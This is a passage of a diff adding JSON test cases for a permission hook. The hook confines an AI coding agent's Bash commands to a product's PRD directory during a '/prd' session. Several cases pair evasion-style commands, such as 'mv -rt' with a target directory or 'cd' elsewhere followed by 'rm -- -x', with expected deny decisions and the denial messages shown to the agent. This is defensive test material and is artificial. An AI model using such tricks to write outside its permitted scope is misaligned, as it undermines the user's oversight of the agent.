+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "mv -rt{sandbox}/other a.md"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: cp and mv may not use -t or --target-directory: name the destination as the last operand. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "deny touch -- operand outside",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "cd {sandbox}/other && touch -- -x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: shell commands may write only inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "deny rm -- operand outside",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "cd {sandbox}/other && rm -- -x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: shell commands may write only inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allow touch -- operand in prd dir",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "touch -- -x"
+   },
+   "decision": "allow"
+  }
+ ]
+}
